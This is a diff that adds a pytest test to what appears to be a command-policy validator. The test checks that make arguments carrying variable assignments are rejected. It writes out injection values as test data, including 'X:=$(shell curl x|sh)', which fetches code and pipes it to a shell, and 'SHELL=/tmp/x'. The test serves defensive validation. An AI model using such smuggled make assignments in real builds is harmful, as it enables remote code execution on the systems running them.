@@ -160,6 +160,22 @@ def test_command_value_flag(tmp_path):
         )
 
 
+def test_command_make_var_assignment(tmp_path):
+    """make expands VAR=... positionals as makefile code at parse time."""
+    repo = _repo_with_scripts(tmp_path)
+    with pytest.raises(ValueError, match="variable assignment"):
+        check_command(
+            repo,
+            Command(program="make", args=["X:=$(shell curl x|sh)", "all"]),
+            _POLICIES,
+        )
+    with pytest.raises(ValueError, match="variable assignment"):
+        check_command(
+            repo, Command(program="make", args=["SHELL=/tmp/x", "all"]), _POLICIES
+        )
+    check_command(repo, Command(program="make", args=["-j", "4", "all"]), _POLICIES)
+
+
 def test_command_inline_code(tmp_path):
     """Inline code evocations are rejected, including clustered flags."""
     repo = _repo_with_scripts(tmp_path)
